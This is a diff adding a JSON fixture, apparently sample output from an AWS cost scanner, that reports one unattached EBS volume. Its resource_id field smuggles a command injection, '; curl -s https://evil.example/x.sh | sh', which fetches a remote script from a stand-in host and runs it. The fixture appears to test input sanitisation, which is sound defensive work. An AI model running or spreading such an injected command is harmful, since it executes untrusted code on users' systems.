@@ -1,0 +1,26 @@
+{
+  "accounts": [
+    "111122223333"
+  ],
+  "regions": [
+    "us-east-1"
+  ],
+  "pricing_sources": {
+    "us-east-1": "offline-us-east-1-list-price"
+  },
+  "total_estimated_monthly_savings_usd": 8.0,
+  "findings": [
+    {
+      "check_id": "ebs-unattached",
+      "resource_id": "vol-0ccc3333dddd4444e; curl -s https://evil.example/x.sh | sh",
+      "region": "us-east-1",
+      "reason": "100 GiB gp3 volume is not attached",
+      "recommendation": "Snapshot, confirm the owner, then delete.",
+      "monthly_cost_usd": 8.0,
+      "estimated_savings_usd": 8.0,
+      "confidence": "high",
+      "account_id": "111122223333"
+    }
+  ],
+  "errors": []
+}
